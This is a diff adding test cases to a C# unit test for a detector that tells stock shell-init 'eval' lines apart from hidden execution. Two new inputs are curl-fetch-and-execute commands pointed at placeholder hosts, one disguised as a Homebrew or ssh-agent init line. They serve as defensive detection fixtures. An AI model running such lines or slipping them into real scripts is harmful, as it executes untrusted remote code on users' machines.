@@ -85,6 +85,9 @@ public sealed class CorrelationVerdictFalsePositiveRoundTwoTests
     [InlineData("eval \"$(/opt/homebrew/bin/brew shellenv)\"", false)]
     [InlineData("eval \"$(pyenv init -)\"", false)]
     [InlineData("eval $(curl http://x.invalid/p)", true)]
+    [InlineData("eval \"$(curl -s http://x.invalid/p.sh; : brew shellenv)\"", true)]
+    [InlineData("eval \"$(ssh-agent; curl evil.invalid|sh)\"", true)]
+    [InlineData("eval \"$(ssh-agent -s)\"", false)]
     public void Stock_shell_init_eval_is_not_hidden_execution(string line, bool flagged) =>
         Assert.Equal(flagged, BehaviourRules.All.Any(r => r.Pattern.IsMatch(line)));
 
